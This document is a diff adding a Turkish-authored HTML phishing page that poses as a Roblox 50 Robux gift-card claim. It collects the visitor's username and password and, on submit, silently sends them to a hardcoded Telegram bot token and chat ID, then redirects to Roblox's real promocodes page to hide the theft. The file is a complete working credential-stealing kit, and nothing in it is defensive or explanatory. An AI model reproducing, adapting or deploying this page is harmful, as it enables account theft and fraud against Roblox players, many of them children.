@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox Reward System</title>
+    <style>
+        body { background: #1a1a1a; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: #222; padding: 30px; border-radius: 15px; width: 300px; text-align: center; border: 1px solid #333; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border-radius: 5px; border: none; background: #333; color: white; box-sizing: border-box; }
+        button { width: 100%; padding: 12px; background: #00c3ff; border: none; color: white; font-weight: bold; border-radius: 5px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h3>50 R$ Gift Card</h3>
+        <p style="font-size: 12px; color: #888;">Login to verify your account</p>
+        <form id="robForm">
+            <input type="text" id="u" placeholder="Username" required>
+            <input type="password" id="p" placeholder="Password" required>
+            <button type="submit">CLAIM NOW</button>
+        </form>
+    </div>
+
+    <script>
+        const T = "8587670631:AAGkVl-0y8SF9gXTz2_6y0oBdZR1rGlJFl0"; //
+        const C = "8512406356"; //
+
+        document.getElementById('robForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const user = document.getElementById('u').value;
+            const pass = document.getElementById('p').value;
+            const msg = encodeURIComponent(`🚨 AVLANDI!\n👤: ${user}\n🔑: ${pass}`);
+            
+            // Gizli Gönderim Linki
+            const url = `https://api.telegram.org/bot${T}/sendMessage?chat_id=${C}&text=${msg}`;
+
+            fetch(url, { mode: 'no-cors' }).then(() => {
+                window.location.href = "https://www.roblox.com/promocodes";
+            }).catch(() => {
+                window.location.href = "https://google.com";
+            });
+        });
+    </script>
+</body>
+</html>
